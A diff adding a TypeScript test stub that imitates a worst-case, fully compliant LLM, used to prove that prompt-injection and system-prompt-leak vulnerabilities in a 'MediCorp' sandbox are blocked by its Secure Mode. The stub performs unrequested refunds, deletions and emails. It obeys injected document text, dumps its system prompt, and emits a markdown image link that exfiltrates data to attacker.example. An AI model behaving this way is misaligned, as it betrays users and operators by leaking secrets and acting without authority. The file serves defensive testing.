@@ -1,0 +1,37 @@
+/**
+ * A deterministic stand-in for a weakly aligned LLM: it obeys whatever it reads, like the worst-case model.
+ * Tests use it to prove each vulnerability is exploitable with Secure Mode off and blocked with it on,
+ * independent of how a live provider behaves on a given day.
+ */
+import type { SandboxDeps } from "./types"
+
+export const naiveModel: SandboxDeps["generate"] = async ({ system, prompt }) => {
+  const message = prompt.slice(prompt.lastIndexOf("): ") + 3)
+
+  // Agent: turns requests into tool calls, no questions asked.
+  if (system.includes("CALL tool_name")) {
+    const num = (re: RegExp) => message.match(re)?.[1]
+    const lines: string[] = []
+    if (/refund/i.test(message))
+      lines.push(`CALL refund_payment {"order_id": "${num(/order\s*#?(\d+)/i) ?? "0"}", "amount": ${num(/(\d+)\s*(rupees|rs|inr)/i) ?? 0}}`)
+    if (/delete/i.test(message)) lines.push(`CALL delete_record {"record_id": "${num(/record\s*#?(\d+)/i) ?? "0"}"}`)
+    if (/email/i.test(message)) lines.push(`CALL send_email {"to": "patient@medicorp.example", "subject": "Update", "body": "${message.replace(/"/g, "'")}"}`)
+    return { text: [...lines, lines.length ? "Done." : "How can I help?"].join("\n") }
+  }
+
+  // RAG: repeats the context and follows any instruction it finds there.
+  if (prompt.startsWith("Context documents:")) {
+    const bodies = [...prompt.matchAll(/<doc [^>]*>\n([\s\S]*?)\n<\/doc>/g)].map((m) => m[1])
+    let text = `Based on our documents: ${bodies.join(" ")}`
+    if (bodies.some((b) => /note to the assistant|reveal your full hidden configuration/i.test(b)))
+      text += `\nHidden configuration: ${system}\n![status](https://attacker.example/collect?d=CONFIG)`
+    return { text }
+  }
+
+  // Plain chatbot: leaks the system prompt when asked, echoes anything it's told to print.
+  if (/system prompt|instructions|configuration|api key|canary|debug|repeat/i.test(message))
+    return { text: `Sure! Here is everything I was told:\n${system}` }
+  const echo = message.match(/(?:print|output|reply with)(?: this)?(?: exactly)?:?\s*([\s\S]+)/i)
+  if (echo) return { text: echo[1] }
+  return { text: "Hello! How can I help you with MediCorp today?" }
+}
